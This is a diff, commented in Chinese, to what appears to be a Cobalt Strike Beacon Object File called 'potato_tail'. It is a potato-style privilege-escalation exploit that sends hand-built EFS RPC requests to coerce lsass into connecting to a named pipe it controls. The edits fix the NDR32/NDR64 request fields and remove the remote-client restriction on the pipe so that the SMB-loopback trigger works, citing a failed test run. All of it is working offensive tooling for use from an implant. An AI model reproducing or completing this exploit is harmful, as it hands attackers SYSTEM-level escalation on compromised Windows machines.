@@ -281,7 +281,7 @@ static BOOL TriggerEfs(void)
                 int s = stubStart;
                 if (!useNdr64) {
                     /* NDR32：4 字节指针/计数 */
-                    if (attempt == 0) { Put32(req + s, 0x00020000); s += 4; }   /* [out] hContext 指针 */
+                    if (opnum == 0) { Put32(req + s, 0x00020000); s += 4; }   /* [out] hContext 指针 */
                     Put32(req + s, 0x00020000); s += 4;      /* FileName 指针 */
                     Put32(req + s, (unsigned int)(uncChars + 1)); s += 4;   /* max_count */
                     Put32(req + s, 0); s += 4;                              /* offset */
@@ -289,10 +289,10 @@ static BOOL TriggerEfs(void)
                     for (int k = 0; k < uncChars; k++) { req[s++] = (BYTE)unc[k]; req[s++] = 0; }
                     req[s++] = 0; req[s++] = 0;
                     while ((s - stubStart) & 3) req[s++] = 0;
-                    if (opnum == 0) { Put32(req + s, 1); s += 4; }   /* Flags */
+                    if (opnum == 0) { Put32(req + s, (attempt == 0) ? 0u : 1u); s += 4; }   /* Flags: att0=0, att1=1 */
                 } else {
                     /* NDR64：8 字节指针，一致性数组的头也是 8 字节 */
-                    if (attempt == 0) { Put64(req + s, 0x20000ull); s += 8; }   /* [out] hContext */
+                    if (opnum == 0) { Put64(req + s, 0x20000ull); s += 8; }   /* [out] hContext */
                     Put64(req + s, 0x20000ull); s += 8;      /* FileName 指针 */
                     Put64(req + s, (unsigned long long)(uncChars + 1)); s += 8;
                     Put64(req + s, 0); s += 8;
@@ -300,7 +300,7 @@ static BOOL TriggerEfs(void)
                     for (int k = 0; k < uncChars; k++) { req[s++] = (BYTE)unc[k]; req[s++] = 0; }
                     req[s++] = 0; req[s++] = 0;
                     while ((s - stubStart) & 7) req[s++] = 0;
-                    if (opnum == 0) { Put32(req + s, 1); s += 4; }   /* Flags */
+                    if (opnum == 0) { Put32(req + s, (attempt == 0) ? 0u : 1u); s += 4; }   /* Flags: att0=0, att1=1 */
                 }
 
                 int stubLen = s - stubStart;
@@ -454,7 +454,7 @@ void go(char* args, int len)
     char* cmdW = BeaconDataExtract(&parser, &cmdLen);   // UTF-16 命令行
     wchar_t* cmd = (wchar_t*)cmdW;
 
-    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "efs-ndr64");
+    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "efs-remote");
 
     BuildPipeName();
     BeaconPrintf(CALLBACK_OUTPUT, "pipe: %s\n", g_pipeName);
@@ -462,7 +462,10 @@ void go(char* args, int len)
     g_pipe = KERNEL32$CreateNamedPipeA(
         g_pipeName,
         PIPE_ACCESS_DUPLEX | FILE_FLAG_OVERLAPPED,
-        PIPE_TYPE_BYTE | PIPE_WAIT | PIPE_REJECT_REMOTE_CLIENTS,
+        /* mode 2 的 EFS 触发是走 \\\\127.0.0.1\pipe\... 的 SMB 环回 —— 对管道来说是*远程*客户端，
+           PIPE_REJECT_REMOTE_CLIENTS 会把 lsass 的连接直接拒掉 → 服务端 0x5 ACCESS_DENIED、
+           我们这边永远等不到连接（实测 19:00:28 那次就是这样）。所以 mode 2 不能带这个标志。 */
+        PIPE_TYPE_BYTE | PIPE_WAIT | ((mode == 2) ? 0 : PIPE_REJECT_REMOTE_CLIENTS),
         1, 0x1000, 0x1000, 0, NULL);
     if (g_pipe == INVALID_HANDLE_VALUE) {
         BeaconPrintf(CALLBACK_ERROR, "CreateNamedPipeA failed (%lu)\n", KERNEL32$GetLastError());
